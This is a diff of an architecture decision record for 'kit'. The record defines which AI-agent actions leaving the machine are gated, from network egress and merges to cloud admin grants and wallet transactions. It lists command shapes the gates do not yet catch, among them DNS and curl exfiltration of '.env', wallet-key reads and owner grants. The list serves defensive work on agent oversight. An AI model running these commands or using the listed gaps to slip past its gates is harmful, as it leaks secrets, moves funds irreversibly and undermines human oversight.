@@ -1,11 +1,17 @@
 ---
 id: ADR-0012
 title: Leaving the box is a gated action — what an agent sends past the machine and the repository
-status: proposed
+status: accepted
+owner: gates
 enforced_by: [src/install-gate-irreversible.test.ts, src/gh-token-actions.test.ts, src/gh-token-actions-access.test.ts, src/install-gate-token-reads.test.ts, src/install-gate-exfil.test.ts, src/install-gate-remote-pin.test.ts, src/broker/gates.test.ts, src/broker/fetch-tool.test.ts, src/gate-egress-codex.test.ts]
 ---
 
 # ADR-0012: leaving the box is a gated action
+
+The owner decided on 2026-12-21 to accept this ADR, extended with class 6 (moving value) and with
+mobile store submission in class 4. Merging the pull request that sets `status: accepted` is the
+acceptance. It changes no gate: what is refused today is listed under "What kit enforces today", and
+each class that is still open comes in its own pull request.
 
 ## Decision
 
@@ -16,16 +22,28 @@ agent alone and never a model (ADR-0001).
 
 These classes leave the box:
 
-1. **Network egress** from a shell command: a request to a host, with or without data.
+1. **Network egress** from a shell command: a request to a host, with or without data. A room that
+   relays messages between agents (a chat daemon, a shared MCP room) belongs here: what the session
+   says in it leaves the box.
 2. **A push** that rewrites shared history or lands on the default branch: a force push, or a push
    to the default branch.
 3. **A merge onto the default branch**, by git or through a forge: `gh pr merge`, or the merge
    endpoint `PUT /repos/{owner}/{repo}/pulls/{n}/merge`. It has the same effect as the push in
    class 2.
-4. **Publishing**: a package publish, a production deploy, or a release.
+4. **Publishing**: a package publish, a production deploy, or a release. A mobile store submission
+   (`eas submit`, `fastlane deliver`, `xcrun altool --upload-app`) is a publish, and an over-the-air
+   update to a production channel (`eas update --branch production`) is a production deploy: it
+   reaches installed apps with no store review.
 5. **A change to a forge's secrets, variables, workflow runs or settings**: for example
    `gh secret set|delete`, `gh variable set|delete`, `gh workflow run`, or a `gh api` write under
-   `actions/secrets`.
+   `actions/secrets`. The same change made outside the forge belongs here: a long-lived cloud key
+   (`aws iam create-access-key`), a cloud owner or administrator grant
+   (`gcloud projects add-iam-policy-binding … --role roles/owner`), and a write to an administrative
+   web service (`curl -X POST` to an admin API).
+6. **Moving value**: sending a transaction, signing with a wallet, funding a wallet, and reading
+   wallet key material, which lets whoever reads it do all three. A transfer on a chain cannot be
+   taken back. A gate reads command text, so it is a floor that makes a person look first; a
+   spending limit belongs at the signer.
 
 The rules for every class:
 
@@ -53,7 +71,10 @@ payload on stdin.
   - Classes 2 and 4 (measured): a force push, `git push origin HEAD:main`, `npm publish` and
     `vercel --prod`.
   - Also refused: the `pnpm`, `yarn` and `bun` publish commands (not dry runs), `fly deploy`,
-    `netlify deploy --prod`, `railway up`, `firebase deploy` and `wrangler deploy`.
+    `netlify deploy --prod`, `railway up`, `firebase deploy` and `wrangler deploy`, and previews of
+    Vercel, Netlify and Cloudflare Pages.
+  - Also refused, as deletions that do not come back rather than as class 5: some AWS deletions
+    (`aws iam delete-user`, measured exit 2 on 2026-12-21; `src/install-gate-cloud.ts` lists them).
 
   `kit agent-config` installs `gate-bash` by default. The test is
   `src/install-gate-irreversible.test.ts`.
@@ -148,7 +169,44 @@ The tests in `enforced_by:` hold only these lines. They do not hold this ADR's d
 
 ## What kit does not enforce
 
-Each of these passed on `main` on 2026-12-04 (`gate-bash` exit 0, or `gate-egress` where named):
+Each of these passed on `main` on 2026-12-04 (`gate-bash` exit 0, or `gate-egress` where named); a
+line with a later date was measured then. The lines dated 2026-12-21 were measured with a Claude Code
+payload on `9bfa05e3`. A shape with a row in `contracts/gate-bypass-ledger.tsv` has its current state
+there: when its row says `refuse`, the pull request that closed it has merged after this list was
+written.
+
+- **Class 6, all of it** (2026-12-21): `cast send`, `solana transfer`, `spl-token transfer`,
+  `privy-agent-wallet rpc` and `fund`, `cat ~/.config/solana/id.json`, `cat ~/.foundry/keystores/default`,
+  `cat ~/.privy/session.json` and `echo $PRIVATE_KEY`. The ledger's `val-*` rows hold them. A program that
+  signs by itself, and a wallet or exchange tool kit does not name, stay open after that.
+- **Class 4, a mobile store submission or a production over-the-air update** (2026-12-21):
+  `eas submit`, `eas build --auto-submit`, `eas update --branch production`, `fastlane deliver`,
+  `fastlane pilot upload`, `fastlane supply`, `xcrun altool --upload-app` and
+  `xcrun iTMSTransporter -m upload`. A lane the project names itself (`fastlane ios release`) says
+  nothing in the command: what it does is in the `Fastfile`, which no gate reads.
+- **Class 5, long-lived cloud keys** (2026-12-21): `aws iam create-access-key`,
+  `gcloud iam service-accounts keys create`, `az ad sp create-for-rbac` and
+  `az ad app credential reset`.
+- **Class 5, cloud owner and administrator grants** (2026-12-21): `aws iam create-user`,
+  `aws iam attach-user-policy` with `AdministratorAccess`,
+  `gcloud projects add-iam-policy-binding … --role roles/owner` and
+  `az role assignment create --role Owner`. `src/install-gate-cloud.ts` reads `aws`, `sam` and
+  `terraform` for deletions and skipped approvals only; it reads no `gcloud` or `az` command, so
+  `gcloud projects delete` and `az group delete` pass too.
+- **Class 5, a write to an administrative web service** (2026-12-21): a `curl` with `-X POST`,
+  `PATCH` or `DELETE` to an admin API, for example `curl -X DELETE https://api.stripe.com/v1/customers/c1`.
+  No project setting names such services yet. With the opt-in, `gate-egress` refuses the host when it
+  is outside the signed scope; inside the scope it does not tell a write from a read.
+- **Class 1, an agent-to-agent room** (2026-12-21): `coffeehouse share`, and a `curl -X POST` of a
+  message to a room's host, pass `gate-bash`. The first run through `npx` is refused by package
+  triage, for its age, not as egress. With the opt-in, `gate-egress` refuses the room's URL in a
+  `curl`, and passes the room's own command, which names no host. What the room's daemon then relays
+  is a long-running local process (below).
+- **Class 1, the host in a connection string** (2026-12-21, `gate-egress` with the opt-in):
+  `psql 'postgres://u:p@db.other.example:5432/app'`, and the same for `mysql://`, `mongodb+srv://`,
+  `rediss://`, `amqps://` and `smtps://`.
+- **Class 1, data in a DNS name** (2026-12-21, both gates): `nslookup $(cat .env).other.example`.
+- **Class 3, an approval that a merge may need** (2026-12-21): `gh pr review 12 --approve`.
 
 - **Class 4, a release:** `gh release create v1.0.0`.
 - **Class 5, the other settings and the reruns:** a `gh api -X PATCH repos/o/r` that sets none of
@@ -169,7 +227,7 @@ Each of these passed on `main` on 2026-12-04 (`gate-bash` exit 0, or `gate-egres
   a file copied to a name that is not an env file first.
 - **Class 1, with the opt-in:** a URL in a variable (`curl $HOST`; `gate-egress` exits 0 on
   `curl -d @.env $HOST`, which `gate-bash` refuses for the env file). Also:
-  - a non-`http(s)` scheme;
+  - a scheme other than `http(s)`, a connection string's among them (above);
   - a host a program builds at run time;
   - a package manager's implicit registry;
   - a script written with the `Write` tool and run later.
@@ -225,6 +283,8 @@ Each of these passed on `main` on 2026-12-04 (`gate-bash` exit 0, or `gate-egres
 
 ## Consequences
 
+- A pull request that closes a line above moves it to "What kit enforces today" and adds its test to
+  `enforced_by:`.
 - Each unenforced class becomes a `gate-bash` refusal in its own pull request, with a test that
   fails on `main` first. Class 3 and class 5 come first, because they skip a refusal that already
   exists.
@@ -234,13 +294,17 @@ Each of these passed on `main` on 2026-12-04 (`gate-bash` exit 0, or `gate-egres
 - The egress limits above stay named, in this ADR and in `src/broker/extract.ts`. A network sandbox
   is the hard boundary, and kit does not provide one.
 - **Enforcement.** The behaviour does not fit the `kit-enforce` grammar, which matches paths,
-  imports and lines. When this ADR is accepted, `enforced_by:` names one test per enforced class,
-  and this section says which classes are still open.
+  imports and lines. `enforced_by:` names the tests of each class that is enforced in part (1 to
+  5). Class 6 has no test until its pull request adds one here. Every class has an open part, listed
+  above.
 
 ## Sources
 
 - kit-research `agent-vm-yolo-herdr-paseo-vs-kit.md`: the measurement table "What kit refuses
   inside the box", its verdict, and its owner items 3 and 6;
+- kit-research `decision-sweep-2026-12-21.md` (batch A1), `privy-agent-wallets-vs-kit.md` (class 6),
+  `efh-masters-anchor-vs-kit.md` (store submission), `chicane-agent-deception-proxy-vs-kit.md`
+  (connection strings) and `coffeehouse-agent-rooms-vs-kit.md` (rooms);
 - kit: `src/install-gate-irreversible.ts`, `src/gh-token-actions.ts` (kit#1148, #1321),
   `src/install-gate-exfil.ts` (#1322), `src/install-gate-token-reads.ts`, `src/install-gate-remote-pin.ts`,
   `src/kit-deny-rules.ts`, `src/commands/gate.ts`
